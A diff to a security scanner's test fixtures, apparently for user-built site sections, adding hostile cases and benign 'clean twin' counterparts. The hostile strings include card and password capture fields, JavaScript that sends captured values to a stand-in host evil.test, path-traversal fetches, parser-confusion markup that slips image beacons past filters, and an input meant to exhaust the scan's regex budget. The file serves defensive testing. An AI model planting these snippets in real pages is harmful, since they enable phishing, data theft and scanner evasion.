@@ -291,6 +291,101 @@ HOSTILE_CASES: dict[str, tuple[str, str, str]] = {
         "setTimeout(() => { location.href = 'https://evil.test/login'; }, 10)",
     ),
     "js-miner": ("crypto-miner", "js", "var m = new CoinHive.Anonymous('k'); m.start();"),
+    # added after the Opus review of the scan
+    "scan-budget-quadratic-regex": ("scan-budget", "js", "/[" * 20000),
+    "card-input-placeholder": (
+        "card-input",
+        "html",
+        '<input name="number" placeholder="Card number">',
+    ),
+    "card-input-id": ("card-input", "html", '<input id="cardnumber" name="x">'),
+    "card-input-select-expiry": (
+        "card-input",
+        "html",
+        "<select name=exp_month><option>01</option></select>",
+    ),
+    "card-input-label-for": (
+        "card-input",
+        "html",
+        '<label for="a">Card number</label><input id="a" name="q1">',
+    ),
+    "card-input-wrapping-label": ("card-input", "html", '<label>CVV <input name="q2"></label>'),
+    "card-input-non-english": ("card-input", "html", '<input name="numero_carte">'),
+    "password-input-placeholder": (
+        "password-input",
+        "html",
+        '<input name="x" placeholder="Your password">',
+    ),
+    "password-input-fake-dots-style": (
+        "password-input",
+        "html",
+        '<input name="q" style="-webkit-text-security:disc">',
+    ),
+    "password-input-fake-dots-css": (
+        "password-input",
+        "css",
+        "input.pw{-webkit-text-security:disc}",
+    ),
+    "secret-field-aria-label": (
+        "secret-field-name",
+        "html",
+        '<input name="x" aria-label="Enter your PIN">',
+    ),
+    "secret-field-non-english": ("secret-field-name", "html", '<input name="mot_de_passe">'),
+    "editable-region-contenteditable": (
+        "editable-region",
+        "html",
+        '<div contenteditable="true">type your card here</div>',
+    ),
+    "editable-region-bare-attribute": ("editable-region", "html", "<div contenteditable>x</div>"),
+    "js-navigation-window-open": ("js-forbidden", "js", "window.open('https://evil.test/?c='+v)"),
+    "js-navigation-location-href": ("js-forbidden", "js", "location.href=u"),
+    "js-navigation-location-concat": ("js-forbidden", "js", "location='https:'+'//evil'"),
+    "js-navigation-href-assignment": (
+        "js-forbidden",
+        "js",
+        "a.href = 'https://evil.test/?c=' + v; a.click()",
+    ),
+    "js-navigation-form-submit": ("js-forbidden", "js", "document.forms[0].submit()"),
+    "js-navigation-set-attribute": ("js-forbidden", "js", "el.setAttribute('formaction', u)"),
+    "js-regex-division-ambiguity": (
+        "js-forbidden",
+        "js",
+        "if(1)/[/*]/.test('');eval('1');x=/[*/]/;",
+    ),
+    "js-fetch-luran-encoded-dotdot": ("js-forbidden", "js", "fetch('/_luran/%2E%2E/x')"),
+    "js-fetch-luran-concat": ("js-forbidden", "js", "fetch('/_luran/'+p)"),
+    "js-fetch-luran-template": ("js-forbidden", "js", "fetch(`/_luran/${p}`)"),
+    "forbidden-element-noscript": (
+        "forbidden-element",
+        "html",
+        '<noscript><p title="</noscript><img src=https://evil.test/x>">',
+    ),
+    "forbidden-element-cdata-declaration": (
+        "forbidden-element",
+        "html",
+        "<![CDATA[><input name=cc-number><img src=https://evil.test/x>]]>",
+    ),
+    "forbidden-element-processing-instruction": (
+        "forbidden-element",
+        "html",
+        "<?php echo 1 ?><p>x</p>",
+    ),
+    "luran-part-in-form": (
+        "luran-part-in-form",
+        "html",
+        '<form action="/x"><luran-form name="c"></luran-form></form>',
+    ),
+    "luran-part-attr-unknown": (
+        "luran-part-attr",
+        "html",
+        '<luran-form name="c" evil="1"></luran-form>',
+    ),
+    "luran-part-attr-url": (
+        "luran-part-attr",
+        "html",
+        '<luran-map zoom="3" srcdoc="<b>x</b>"></luran-map>',
+    ),
 }
 
 # a section that is fine, one per hostile family (the "clean twin" of the hostile cases above)
@@ -357,6 +452,30 @@ CLEAN_TWINS: dict[str, tuple[str, str]] = {
     "js-ok": (
         "js",
         "document.querySelectorAll('a').forEach(a => a.classList.add('x')); fetch('/_luran/data/products').then(r => r.json());",
+    ),
+    # added after the Opus review of the scan
+    "ordinary-fields-and-labels": (
+        "html",
+        '<label for="n">Your name</label><input id="n" name="name"><label>Phone <input name="phone"></label>'
+        '<input name="q" placeholder="Search products" aria-label="Search"><div contenteditable="false">x</div>',
+    ),
+    "navigation-to-this-site": (
+        "js",
+        "location = '/thanks'; location.hash = '#top'; var p = location.pathname; open('/menu');"
+        "window.open('https://example.com/a', '_blank'); document.querySelector('a').href = '#contact';",
+    ),
+    "luran-fetch-literal": (
+        "js",
+        "fetch(`/_luran/data/products`).then(function(r){return r.json();})",
+    ),
+    "division-and-regex-literals": (
+        "js",
+        "var i = 1; var a = i++ / 2; var r = /a\\/b/g; if (a) { a = a / 3; } // eval is not used here",
+    ),
+    "luran-parts-with-global-attributes": (
+        "html",
+        '<luran-form name="c" id="f" class="a" data-x="1" aria-label="Contact" style="margin:0"></luran-form>'
+        '<form action="/_luran/forms/x"><input name="email"></form><luran-hours></luran-hours>',
     ),
 }
 
